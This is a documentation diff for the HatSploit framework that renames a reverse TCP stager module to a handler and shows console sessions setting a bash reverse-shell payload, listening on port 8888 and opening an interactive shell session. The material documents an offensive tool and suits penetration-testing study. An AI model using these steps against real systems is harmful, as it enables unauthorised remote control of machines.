@@ -18,11 +18,11 @@ For learning how to write HatSploit payloads: [[Writing Payloads]]
 For using payload with a module, you should not use the `use` command or something like this, just do `set PAYLOAD <payload>` if the module has a `PAYLOAD` option available (get a list of module options - `show options`).
 
 ```
-(hsf)> use exploit/unix/stager/reverse_tcp
+(hsf)> use exploit/unix/handler/reverse_tcp
 [*] Using default payload unix/generic/bash_reverse_tcp...
-(hsf: exploit: Reverse TCP Stager)> show options
+(hsf: exploit: Reverse TCP Handler)> show options
 
-Module Options (exploit/unix/stager/reverse_tcp):
+Module Options (exploit/unix/handler/reverse_tcp):
 
     Option     Value                            Required    Description                 
     ------     -----                            --------    -----------                 
@@ -58,7 +58,7 @@ Payload Options (unix/generic/bash_reverse_tcp):
 Let's run this module and wait for reverse shell connections after the connection will be accepted, the module will send our configured payload to a target.
 
 ```
-(hsf: exploit: Reverse TCP Stager)> run -j
+(hsf: exploit: Reverse TCP Handler)> run -j
 [*] Running module as a background job...
 [i] Module started as a background job 0.
 [*] Listening on port 8888...
@@ -68,7 +68,7 @@ Let's run this module and wait for reverse shell connections after the connectio
 [*] Listening on port 8888...
 [*] Establishing connection...
 [+] Session 0 opened!
-(hsf: exploit: Reverse TCP Stager)> sessions -i 0
+(hsf: exploit: Reverse TCP Handler)> sessions -i 0
 [*] Interacting with session 0...
 [+] Interactive connection spawned!
 [i] Type commands below.
